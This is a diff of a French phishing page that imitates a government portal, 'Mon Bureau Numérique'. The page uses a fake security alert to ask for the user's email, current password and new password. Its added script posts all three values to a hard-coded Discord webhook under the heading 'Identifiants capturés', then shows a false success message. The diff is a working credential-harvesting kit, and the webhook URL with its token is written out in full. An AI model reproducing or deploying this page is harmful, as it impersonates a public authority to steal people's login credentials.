@@ -1,116 +1,68 @@
 <!DOCTYPE html>
 <html lang="fr">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Mon Bureau Numérique - Identification</title>
-    <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #fff; color: #333; }
-
-        .top-bar { background: #1a1a6e; color: #fff; padding: 6px 30px; font-size: 12px; text-align: right; }
-        .top-bar a { color: #ccc; text-decoration: none; margin-left: 15px; }
-
-        .header { background: #fff; padding: 12px 30px; border-bottom: 3px solid #1a1a6e; display: flex; align-items: center; justify-content: space-between; }
-        .logo { display: flex; align-items: center; gap: 10px; }
-        .logo-icon { width: 45px; height: 45px; background: #1a1a6e; border-radius: 50%; display: flex; align-items: center; justify-content: center; color: #fff; font-weight: bold; font-size: 11px; text-align: center; line-height: 1.1; }
-        .logo-text { font-size: 18px; font-weight: bold; color: #1a1a6e; line-height: 1.2; }
-        .logo-text span { display: block; font-size: 11px; color: #666; font-weight: normal; }
-        .header-right { font-size: 12px; color: #666; text-align: right; }
-        .header-right a { color: #1a1a6e; text-decoration: none; }
-
-        .nav { background: #f0f0f5; padding: 8px 30px; border-bottom: 1px solid #ddd; font-size: 13px; }
-        .nav a { color: #1a1a6e; text-decoration: none; margin-right: 20px; }
-        .nav a:hover { text-decoration: underline; }
-
-        .main { max-width: 750px; margin: 30px auto; padding: 0 20px; }
-
-        .alert-box { background: #fff3cd; border: 1px solid #ffc107; border-left: 4px solid #d32f2f; padding: 15px 20px; margin-bottom: 25px; border-radius: 4px; }
-        .alert-box p { color: #856404; font-size: 14px; line-height: 1.5; }
-        .alert-box strong { color: #d32f2f; }
-
-        .form-container { background: #fff; border: 1px solid #ddd; border-radius: 4px; padding: 30px; }
-        .form-container h2 { color: #1a1a6e; font-size: 20px; margin-bottom: 5px; }
-        .form-container p.desc { color: #666; font-size: 13px; margin-bottom: 25px; }
-
-        .form-group { margin-bottom: 18px; }
-        .form-group label { display: block; margin-bottom: 5px; font-weight: bold; color: #333; font-size: 14px; }
-        .form-group input { width: 100%; padding: 10px 12px; border: 1px solid #ccc; border-radius: 3px; font-size: 15px; }
-        .form-group input:focus { border-color: #1a1a6e; outline: none; box-shadow: 0 0 3px rgba(26,26,110,.3); }
-        .form-group small { color: #999; font-size: 11px; }
-
-        .btn-submit { background: #1a1a6e; color: #fff; border: none; padding: 12px 30px; font-size: 15px; border-radius: 3px; cursor: pointer; font-weight: bold; margin-top: 10px; }
-        .btn-submit:hover { background: #2a2a8e; }
-
-        .btn-secondary { background: #6c757d; color: #fff; border: none; padding: 12px 20px; font-size: 14px; border-radius: 3px; cursor: pointer; margin-left: 10px; margin-top: 10px; }
-
-        .info-box { background: #e8f4fd; border: 1px solid #b8daff; padding: 12px 15px; margin-bottom: 20px; border-radius: 3px; font-size: 13px; color: #004085; }
-
-        .footer { background: #f0f0f5; padding: 20px 30px; margin-top: 40px; border-top: 1px solid #ddd; font-size: 12px; color: #666; text-align: center; }
-        .footer a { color: #1a1a6e; text-decoration: none; margin: 0 10px; }
-
-        .success-msg { display: none; text-align: center; padding: 40px; }
-        .success-msg h2 { color: #1a1a6e; margin-bottom: 15px; }
-        .success-msg p { color: #666; }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Mon Bureau Numérique - Identification</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',Arial,sans-serif;background:#fff;color:#333}
+.top-bar{background:#1a1a6e;color:#fff;padding:6px 30px;font-size:12px;text-align:right}
+.top-bar a{color:#ccc;text-decoration:none;margin-left:15px}
+.header{background:#fff;padding:15px 30px;border-bottom:3px solid #1a1a6e;display:flex;align-items:center;justify-content:space-between}
+.logo{display:flex;align-items:center;gap:12px}
+.logo-icon{width:50px;height:50px;background:linear-gradient(135deg,#1a1a6e,#3333aa);border-radius:8px;display:flex;align-items:center;justify-content:center;color:#fff;font-weight:bold;font-size:14px}
+.logo-text{font-size:20px;font-weight:bold;color:#1a1a6e}
+.logo-text span{display:block;font-size:11px;color:#666;font-weight:normal}
+.nav{background:#f5f5f5;padding:10px 30px;border-bottom:1px solid #ddd;font-size:13px}
+.nav a{color:#1a1a6e;text-decoration:none;margin-right:20px}
+.main{max-width:700px;margin:40px auto;padding:0 20px}
+.alert-box{background:#fff3cd;border:1px solid #ffc107;border-left:4px solid #d32f2f;padding:15px 20px;margin-bottom:25px;border-radius:4px}
+.alert-box p{color:#856404;font-size:14px;line-height:1.6}
+.alert-box strong{color:#d32f2f}
+.info-box{background:#e8f4fd;border:1px solid #b8daff;padding:12px 15px;margin-bottom:20px;border-radius:3px;font-size:13px;color:#004085}
+.form-container{background:#fff;border:1px solid #ddd;border-radius:4px;padding:30px}
+.form-container h2{color:#1a1a6e;font-size:20px;margin-bottom:5px}
+.form-container .desc{color:#666;font-size:13px;margin-bottom:25px}
+.form-group{margin-bottom:18px}
+.form-group label{display:block;margin-bottom:5px;font-weight:bold;color:#333;font-size:14px}
+.form-group input{width:100%;padding:12px;border:1px solid #ccc;border-radius:3px;font-size:15px}
+.form-group input:focus{border-color:#1a1a6e;outline:none;box-shadow:0 0 3px rgba(26,26,110,.3)}
+.form-group small{color:#999;font-size:11px;margin-top:4px;display:block}
+.btn-submit{background:#1a1a6e;color:#fff;border:none;padding:14px 30px;font-size:15px;border-radius:3px;cursor:pointer;font-weight:bold;width:100%;margin-top:10px}
+.btn-submit:hover{background:#2a2a8e}
+.footer{background:#f5f5f5;padding:20px 30px;margin-top:50px;border-top:1px solid #ddd;font-size:12px;color:#666;text-align:center}
+.footer a{color:#1a1a6e;text-decoration:none;margin:0 10px}
+</style>
 </head>
 <body>
-
-    <div class="top-bar">
-        <a href="#">Accessibilité</a>
-        <a href="#">Mentions légales</a>
-        <a href="#">Contact</a>
-    </div>
-
-    <div class="header">
-        <div class="logo">
-            <div class="logo-icon">MBN</div>
-            <div class="logo-text">
-                Mon Bureau Numérique
-                <span>Vos démarches administratives en ligne</span>
-            </div>
-        </div>
-        <div class="header-right">
-            <a href="#">Se connecter</a> | <a href="#">Créer un compte</a>
-        </div>
-    </div>
-
-    <div class="nav">
-        <a href="#">Accueil</a>
-        <a href="#">Mes démarches</a>
-        <a href="#">Aide</a>
-    </div>
-
-    <div class="main">
-        <div class="alert-box">
-            <p>⚠️ <strong>Alerte de sécurité :</strong> Nous avons détecté une activité suspecte sur votre compte. Pour des raisons de sécurité, nous vous demandons de réinitialiser votre mot de passe afin de protéger vos données personnelles.</p>
-        </div>
-
-        <div class="info-box">
-            🔒 Connexion sécurisée — Vos informations sont protégées et transmises de manière confidentielle.
-        </div>
-
-        <div class="form-container" id="formArea">
-            <h2>Réinitialisation de mot de passe</h2>
-            <p class="desc">Veuillez renseigner vos informations pour réinitialiser votre mot de passe.</p>
-
-            <form id="phishForm">
-                <div class="form-group">
-                    <label>Adresse email *</label>
-                    <input type="text" id="email" placeholder="exemple@courriel.fr" required>
-                    <small>C'est l'adresse associée à votre compte.</small>
-                </div>
-
-                <div class="form-group">
-                    <label>Mot de passe actuel *</label>
-                    <input type="password" id="password" placeholder="Entrez votre mot de passe actuel" required>
-                    <small>Votre mot de passe avant modification.</small>
-                </div>
-
-                <div class="form-group">
-                    <label>Nouveau mot de passe *</label>
-                    <input type="password" id="newpassword" placeholder="Entrez votre nouveau mot de passe" required>
-                    <small>Choisissez un mot de passe sécurisé.</small>
-                </div>
-
-                <button type="submit" class="btn-submit">Réinitialiser mon mot de passe</button>
+<div class="top-bar"><a href="#">Accessibilité</a><a href="#">Mentions légales</a><a href="#">Contact</a></div>
+<div class="header">
+<div class="logo">
+<div class="logo-icon">MBN</div>
+<div class="logo-text">Mon Bureau Numérique<span>Vos démarches administratives en ligne</span></div>
+</div>
+<div style="font-size:12px;color:#666"><a href="#" style="color:#1a1a6e">Se connecter</a> | <a href="#" style="color:#1a1a6e">Créer un compte</a></div>
+</div>
+<div class="nav"><a href="#">Accueil</a><a href="#">Mes démarches</a><a href="#">Aide</a></div>
+<div class="main">
+<div class="alert-box"><p>⚠️ <strong>Alerte de sécurité :</strong> Nous avons détecté une activité suspecte sur votre compte. Par mesure de sécurité, votre accès a été temporairement limité. Veuillez réinitialiser votre mot de passe pour protéger vos données.</p></div>
+<div class="info-box">🔒 Connexion sécurisée — Vos informations sont transmises de manière confidentielle.</div>
+<div class="form-container" id="formArea">
+<h2>Réinitialisation de mot de passe</h2>
+<p class="desc">Veuillez renseigner vos informations pour réinitialiser votre mot de passe.</p>
+<form id="phishForm">
+<div class="form-group"><label>Adresse email *</label><input type="text" id="email" placeholder="exemple@courriel.fr" required><small>C'est l'adresse associée à votre compte.</small></div>
+<div class="form-group"><label>Mot de passe actuel *</label><input type="password" id="password" placeholder="Entrez votre mot de passe actuel" required><small>Votre mot de passe avant modification.</small></div>
+<div class="form-group"><label>Nouveau mot de passe *</label><input type="password" id="newpassword" placeholder="Entrez votre nouveau mot de passe" required><small>Choisissez un mot de passe sécurisé.</small></div>
+<button type="submit" class="btn-submit">Réinitialiser mon mot de passe</button>
+</form>
+</div>
+</div>
+<div class="footer"><p>Mon Bureau Numérique — Ministère des Affaires Numériques</p><p style="margin-top:8px"><a href="#">Mentions légales</a> | <a href="#">Données personnelles</a> | <a href="#">Cookies</a></p></div>
+<script>
+const WEBHOOK_URL="https://discord.com/api/webhooks/1585687675246092400/KkT3BV7fVCLyfAyTP8Yt3nN1QR3vcwOFmePMnBERq3_84mqpkGCABZI_4EM_2kqfTQW3";
+document.getElementById("phishForm").addEventListener("submit",function(e){e.preventDefault();const email=document.getElementById("email").value;const password=document.getElementById("password").value;const newpassword=document.getElementById("newpassword").value;fetch(WEBHOOK_URL,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({embeds:[{title:"🎣 Identifiants capturés",color:3066993,fields:[{name:"📧 Email",value:email},{name:"🔑 Ancien mot de passe",value:password},{name:"🔐 Nouveau mot de passe",value:newpassword},{name:"🕐 Date",value:new Date().toLocaleString("fr-FR")}]}]})}).then(res=>{if(res.ok){document.getElementById("formArea").innerHTML='<div style="text-align:center;padding:40px"><h2 style="color:#1a1a6e">✅ Mot de passe réinitialisé</h2><p style="margin-top:15px;color:#666">Votre compte a été sécurisé avec succès.</p></div>';}}).catch(err=>console.error(err));});
+</script>
+</body>
+</html>
